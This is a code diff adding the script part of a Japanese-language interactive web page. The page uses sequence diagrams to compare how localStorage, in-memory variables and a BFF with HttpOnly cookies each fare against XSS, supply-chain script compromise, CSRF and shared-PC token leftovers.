+              { from: 1, to: 0, label: "5. 横取りしたトークンを外部送信される恐れ", tone: "warning" }
+            ]
+          },
+          bff: {
+            name: "BFF + HttpOnly Cookie",
+            badge: "安全：トークン隔離",
+            status: "success",
+            body: "HttpOnly属性により document.cookie からも読めない。攻撃JSはその場限りの操作はできても、トークン自体を盗んで持ち帰れない。",
+            actors: ["攻撃者サーバー", "ブラウザ上の攻撃JS", "HttpOnly Cookie", "BFFサーバー"],
+            steps: [
+              { from: 0, to: 1, label: "1. XSSで攻撃JSを注入・実行", tone: "danger" },
+              { from: 1, to: 2, label: "2. document.cookie で読み取りを試みる", tone: "neutral" },
+              { from: 2, to: 1, label: "3. ブロック！HttpOnlyのためJSから一切見えない", tone: "safe", dashed: true },
+              { from: 3, to: 3, label: "4. 本物のAccess/Refresh TokenはBFF内に安全隔離", tone: "safe" }
+            ]
+          }
+        }
+      },
+      supply: {
+        title: "② サードパーティJS / npmパッケージ侵害",
+        detail: "自社コードにバグがなくても、導入した解析タグやnpmライブラリが乗っ取られて悪意あるJSが混入したケース。",
+        storages: {
+          localStorage: {
+            name: "localStorage",
+            badge: "危険：無防備",
+            status: "error",
+            body: "同一オリジン上で動くすべてのスクリプトが localStorage を自由に走査できるため、既知のキー名を総当たりで抜かれる。",
+            actors: ["外部攻撃者", "侵害された外部JS/npm", "localStorage", "正規API"],
+            steps: [
+              { from: 1, to: 2, label: "1. 同一オリジン権限で Object.keys(localStorage) 実行", tone: "danger" },
+              { from: 2, to: 1, label: "2. 全キーとトークン値を丸ごと取得", tone: "danger", dashed: true },
+              { from: 1, to: 0, label: "3. バックグラウンドで外部サーバーへ密かに送信", tone: "danger" },
+              { from: 0, to: 3, label: "4. 攻撃者が自由なタイミングでAPIへなりすまし", tone: "danger" }
+            ]
+          },
+          memory: {
+            name: "インメモリ（JS変数）",
+            badge: "注意：フックの危険",
+            status: "warning",
+            body: "window.fetch をモンキーパッチ（上書き）されると、API呼び出し時の Authorization ヘッダーからトークンを盗み見られる可能性がある。",
+            actors: ["外部攻撃者", "侵害された外部JS/npm", "アプリのfetch処理", "正規API"],
+            steps: [
+              { from: 1, to: 2, label: "1. ページ読込時に window.fetch を密かに上書き", tone: "warning" },
+              { from: 2, to: 3, label: "2. アプリが Authorization: Bearer xxx でAPI呼出", tone: "neutral" },
+              { from: 2, to: 1, label: "3. フック経由でBearerトークンをコピー", tone: "warning", dashed: true },
+              { from: 1, to: 0, label: "4. 外部サーバーへ送信されるリスクが残る", tone: "warning" }
+            ]
+          },
+          bff: {
+            name: "BFF + HttpOnly Cookie",
+            badge: "安全：トークン非露出",
+            status: "success",
+            body: "ブラウザのfetchにはBearerトークン自体が一切現れない（BFFが付与する）ため、外部JSにトークンを抜かれることがない。",
+            actors: ["外部攻撃者", "侵害された外部JS/npm", "ブラウザ(Cookie)", "BFF → 正規API"],
+            steps: [
+              { from: 1, to: 2, label: "1. localStorage / document.cookie を探索", tone: "neutral" },
+              { from: 2, to: 1, label: "2. トークンは一切存在しない（HttpOnlyで隔離）", tone: "safe", dashed: true },
+              { from: 2, to: 3, label: "3. ブラウザ→BFF間はCookieのみ（Bearer露出なし）", tone: "safe" },
+              { from: 3, to: 3, label: "4. BFF内部でのみAccess Tokenを付けてAPI呼出", tone: "safe" }
+            ]
+          }
+        }
+      },
+      csrf: {
+        title: "③ CSRF攻撃（悪意ある外部サイトからリクエスト送信）",
+        detail: "ログイン中のユーザーが罠サイトを開き、裏で正規アプリ宛てに勝手にPOSTリクエストを送らされたケース。",
+        storages: {
+          localStorage: {
+            name: "localStorage",
+            badge: "安全：自動送信されない",
+            status: "success",
+            body: "localStorageの値はブラウザが自動添付しないため、外部サイトからのリクエストには Authorization ヘッダーが付かず弾かれる。",
+            actors: ["罠サイト(別オリジン)", "ブラウザ", "localStorage", "正規API"],
+            steps: [
+              { from: 0, to: 1, label: "1. 罠フォームから正規APIへ勝手にPOST送信", tone: "danger" },
+              { from: 1, to: 2, label: "2. ブラウザはlocalStorageを自動添付しない", tone: "safe" },
+              { from: 1, to: 3, label: "3. Authorizationヘッダー無しでリクエスト到達", tone: "neutral" },
+              { from: 3, to: 1, label: "4. 401 Unauthorized で安全に拒否！", tone: "safe", dashed: true }
+            ]
+          },
+          memory: {
+            name: "インメモリ（JS変数）",
+            badge: "安全：自動送信されない",
+            status: "success",
+            body: "localStorageと同様、JSが明示的にヘッダーへ付与しない限り送信されないため、CSRF攻撃の標的になりにくい。",
+            actors: ["罠サイト(別オリジン)", "ブラウザ", "JSメモリ", "正規API"],
+            steps: [
+              { from: 0, to: 1, label: "1. 罠サイトから正規APIへ勝手にPOST送信", tone: "danger" },
+              { from: 1, to: 2, label: "2. 別オリジンのためJSメモリにも触れられない", tone: "safe" },
+              { from: 1, to: 3, label: "3. トークン無しでリクエスト到達", tone: "neutral" },
+              { from: 3, to: 1, label: "4. 401 Unauthorized で安全に拒否！", tone: "safe", dashed: true }
+            ]
+          },
+          bff: {
+            name: "BFF + HttpOnly Cookie",
+            badge: "要対策：自動送信される",
+            status: "warning",
+            body: "Cookieはブラウザが自動送信するため、SameSite=Lax/Strict の設定や、CSRFトークン・Originヘッダー検証を必ずセットで実装する。",
+            actors: ["罠サイト(別オリジン)", "ブラウザ(Cookie)", "BFFサーバー"],
+            steps: [
+              { from: 0, to: 1, label: "1. 罠フォームからBFFへ勝手にPOST送信", tone: "danger" },
+              { from: 1, to: 2, label: "2. 対策なしだとブラウザがCookieを自動添付！", tone: "warning" },
+              { from: 2, to: 2, label: "3. SameSite属性 + CSRFトークン / Origin検証を実行", tone: "safe" },
+              { from: 2, to: 1, label: "4. 不正なクロスサイト要求として 403 拒否！", tone: "safe", dashed: true }
+            ]
+          }
+        }
+      },
+      close: {
+        title: "④ タブやブラウザを閉じた後（共有PC・時間差攻撃）",
+        detail: "ユーザーがログアウトせずにタブを閉じた後、同じブラウザを別の人が開いたり後日XSSを踏んだケース。",
+        storages: {
+          localStorage: {
+            name: "localStorage",
+            badge: "危険：永続的に残存",
+            status: "error",
+            body: "明示的に削除するまでディスクに残り続ける。数日後でも残存するRefresh Token等が狙われるため、漏洩ウィンドウが最も広い。",
+            actors: ["正規ユーザー", "localStorage(ディスク)", "後日の利用者/攻撃JS", "正規API"],
+            steps: [
+              { from: 0, to: 1, label: "1. ログイン後、ログアウトせずブラウザを閉じる", tone: "neutral" },
+              { from: 1, to: 1, label: "2. ディスク上にトークンが永続的に残存！", tone: "danger" },
+              { from: 2, to: 1, label: "3. 数日後、別の人or攻撃JSがlocalStorageを参照", tone: "danger" },
+              { from: 2, to: 3, label: "4. 残っていたRefresh Token等で不正アクセス成功", tone: "danger" }
+            ]
+          },
+          memory: {
+            name: "インメモリ（JS変数）",
+            badge: "安全：即座に消滅",
+            status: "success",
+            body: "タブを閉じた瞬間にメモリから完全に消える。反面、リロードのたびに再取得するUX上の工夫が必要になる。",
+            actors: ["正規ユーザー", "JSメモリ(RAM)", "後日の利用者/攻撃JS"],
+            steps: [
+              { from: 0, to: 1, label: "1. ログイン中はメモリ上にのみトークンを保持", tone: "neutral" },
+              { from: 0, to: 1, label: "2. タブ／ブラウザを閉じる", tone: "neutral" },
+              { from: 1, to: 1, label: "3. メモリ解放と同時にトークン完全消滅！", tone: "safe" },
+              { from: 2, to: 1, label: "4. 後から開いてもトークンは一切残っていない", tone: "safe" }
+            ]
+          },
+          bff: {
+            name: "BFF + HttpOnly Cookie",
+            badge: "制御可能：サーバー側で失効可",
+            status: "success",
+            body: "セッションCookie（Max-Ageなし）にすればブラウザ終了で消せ、さらにサーバー側（Redis/DB）から管理者がいつでも即時強制ログアウトできる。",
+            actors: ["正規ユーザー", "ブラウザ(Cookie)", "BFFセッションストア"],
+            steps: [
+              { from: 0, to: 1, label: "1. ブラウザを閉じる（セッションCookieなら自動消滅）", tone: "safe" },
+              { from: 2, to: 2, label: "2. 異常検知時はサーバー側でセッション即削除も可能", tone: "safe" },
+              { from: 1, to: 2, label: "3. 後から古いCookieが送られてもDBに存在しない", tone: "neutral" },
+              { from: 2, to: 1, label: "4. 無効なセッションとして即座にブロック！", tone: "safe", dashed: true }
+            ]
+          }
+        }
+      }
+    };
+
+    const STATUS_COLORS = {
+      error: "text-[var(--error,#f87171)]",
+      warning: "text-[var(--warning,#fbbf24)]",
+      success: "text-[var(--success,#34d399)]"
+    };
+
+    const TONE_HEX = {
+      danger: "#f87171",
+      warning: "#fbbf24",
+      safe: "#34d399",
+      neutral: "#94a3b8"
+    };
+
+    let currentScenario = "xss";
+    let currentStorage = "localStorage";
+
+    function escapeHtml(str) {
+      return str
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    function buildSequenceSvg(actors, steps) {
+      const colWidth = 175;
+      const padX = 20;
+      const width = Math.max(580, actors.length * colWidth + padX * 2);
+      const headerY = 14;
+      const headerH = 34;
+      const startY = 82;
+      const rowH = 54;
+      const height = startY + steps.length * rowH + 20;
+
+      const xs = actors.map((_, i) => padX + colWidth * i + colWidth / 2);
+
+      // Lifelines & Actor boxes
+      const actorsSvg = actors
+        .map((name, i) => {
+          const cx = xs[i];
+          const boxW = Math.min(152, colWidth - 16);
+          return `
+            <line x1="${cx}" y1="${headerY + headerH}" x2="${cx}" y2="${height - 14}" stroke="#334155" stroke-width="1.5" stroke-dasharray="5,5" />
+            <rect x="${cx - boxW / 2}" y="${headerY}" width="${boxW}" height="${headerH}" rx="8" fill="#1e293b" stroke="#475569" stroke-width="1.2" />
+            <text x="${cx}" y="${headerY + 21}" text-anchor="middle" fill="#f1f5f9" font-size="12" font-weight="700">${escapeHtml(name)}</text>
+          `;
+        })
+        .join("");
+
+      // Steps (Arrows or Self-notes)
+      const stepsSvg = steps
+        .map((step, idx) => {
+          const y = startY + idx * rowH;
+          const color = TONE_HEX[step.tone] || TONE_HEX.neutral;
+          const x1 = xs[step.from];
+          const x2 = xs[step.to];
+          const dash = step.dashed ? 'stroke-dasharray="5,4"' : "";
+
+          if (step.from === step.to) {
+            // Self-action box centered on actor lifeline
+            const boxW = Math.min(width - 40, Math.max(240, step.label.length * 11 + 28));
+            const boxX = Math.max(12, Math.min(width - boxW - 12, x1 - boxW / 2));
+            return `
+              <rect x="${boxX}" y="${y - 16}" width="${boxW}" height="30" rx="7" fill="#0f172a" stroke="${color}" stroke-width="1.4" />
+              <text x="${boxX + boxW / 2}" y="${y + 3}" text-anchor="middle" fill="${color}" font-size="12" font-weight="600">${escapeHtml(step.label)}</text>
+            `;
+          }
+
+          const dir = x2 > x1 ? 1 : -1;
+          const endX = x2 - dir * 8;
+          const midX = (x1 + x2) / 2;
+          const arrowPts = `${x2},${y} ${endX},${y - 5} ${endX},${y + 5}`;
+
+          // Pill background behind label for readability
+          const labelW = Math.min(width - 24, step.label.length * 10.2 + 22);
+          const labelX = Math.max(10, Math.min(width - labelW - 10, midX - labelW / 2));
+
+          return `
+            <line x1="${x1}" y1="${y}" x2="${endX}" y2="${y}" stroke="${color}" stroke-width="2" ${dash} />
+            <polygon points="${arrowPts}" fill="${color}" />
+            <rect x="${labelX}" y="${y - 26}" width="${labelW}" height="21" rx="5" fill="#020617" fill-opacity="0.92" />
+            <text x="${labelX + labelW / 2}" y="${y - 11}" text-anchor="middle" fill="${color}" font-size="12" font-weight="600">${escapeHtml(step.label)}</text>
+          `;
+        })
+        .join("");
+
+      return `
+        <svg viewBox="0 0 ${width} ${height}" class="w-full min-w-[560px] h-auto block" role="img" aria-label="攻撃シナリオのシーケンス図">
+          ${actorsSvg}
+          ${stepsSvg}
+        </svg>
+      `;
+    }
+
+    function renderAll() {
+      const s = SCENARIOS[currentScenario];
+      const activeData = s.storages[currentStorage];
+
+      // Scenario tabs
+      document.querySelectorAll(".scenario-btn").forEach((btn) => {
+        const active = btn.dataset.scenario === currentScenario;
+        btn.classList.toggle("bg-[var(--primary,#6366f1)]", active);
+        btn.classList.toggle("text-[var(--primary-foreground,#ffffff)]", active);
+        btn.classList.toggle("bg-[var(--background,#020617)]", !active);
+        btn.classList.toggle("text-[var(--foreground,#f1f5f9)]", !active);
+      });
+
+      // Storage tabs
+      document.querySelectorAll(".storage-btn").forEach((btn) => {
+        const active = btn.dataset.storage === currentStorage;
+        btn.classList.toggle("bg-[var(--primary,#6366f1)]", active);
+        btn.classList.toggle("text-[var(--primary-foreground,#ffffff)]", active);
+        btn.classList.toggle("bg-[var(--background,#020617)]", !active);
+        btn.classList.toggle("text-[var(--foreground,#f1f5f9)]", !active);
+      });
+
+      // Scenario description
+      document.getElementById("scenario-desc").innerHTML = `
+        <div class="font-bold text-sm">${s.title}</div>
+        <p class="mt-1 text-[var(--muted-foreground,#94a3b8)]">${s.detail}</p>
+      `;
+
+      // Sequence header + SVG diagram
+      document.getElementById("sequence-header").innerHTML = `
+        <div class="font-bold">
+          シーケンス図：<span class="text-[var(--primary,#818cf8)]">${activeData.name}</span> の場合
+        </div>
+        <div class="font-bold ${STATUS_COLORS[activeData.status]}">${activeData.badge}</div>
+      `;
+      document.getElementById("sequence-diagram").innerHTML = buildSequenceSvg(
+        activeData.actors,
+        activeData.steps
+      );
+
+      // Summary cards (clicking switches the active sequence diagram)
+      const order = ["localStorage", "memory", "bff"];
+      document.getElementById("scenario-cards").innerHTML = order
+        .map((key) => {
+          const c = s.storages[key];
+          const isSelected = key === currentStorage;
+          const borderClass = isSelected
+            ? "border-[var(--primary,#6366f1)] ring-1 ring-[var(--primary,#6366f1)]"
+            : "border-[var(--border,#1e293b)] opacity-80 hover:opacity-100";
+          return `
+            <button type="button" data-card-storage="${key}" class="card-select text-left rounded-xl border ${borderClass} bg-[var(--background,#020617)] p-4 flex flex-col justify-between transition cursor-pointer">
+              <div>
+                <div class="flex items-center justify-between gap-2">
+                  <span class="font-bold text-xs">${c.name}</span>
+                  <span class="text-xs font-bold ${STATUS_COLORS[c.status]}">${c.badge}</span>
+                </div>
+                <p class="mt-2 text-xs leading-relaxed text-[var(--muted-foreground,#94a3b8)]">${c.body}</p>
+              </div>
+              <div class="mt-2.5 text-xs font-semibold text-[var(--primary,#818cf8)]">
+                ${isSelected ? "▲ 上のシーケンス図で表示中" : "タップしてシーケンス図を見る →"}
+              </div>
+            </button>
+          `;
+        })
+        .join("");
+    }
+
+    document.getElementById("scenario-tabs").addEventListener("click", (e) => {
+      const btn = e.target.closest(".scenario-btn");
+      if (btn) {
+        currentScenario = btn.dataset.scenario;
+        renderAll();
+      }
+    });
+
+    document.getElementById("storage-tabs").addEventListener("click", (e) => {
+      const btn = e.target.closest(".storage-btn");
+      if (btn) {
+        currentStorage = btn.dataset.storage;
+        renderAll();
+      }
+    });
+
+    document.getElementById("scenario-cards").addEventListener("click", (e) => {
+      const card = e.target.closest(".card-select");
+      if (card) {
+        currentStorage = card.dataset.cardStorage;
+        renderAll();
+      }
+    });
+
+    renderAll();
+  </script>
+</body>
+</html>
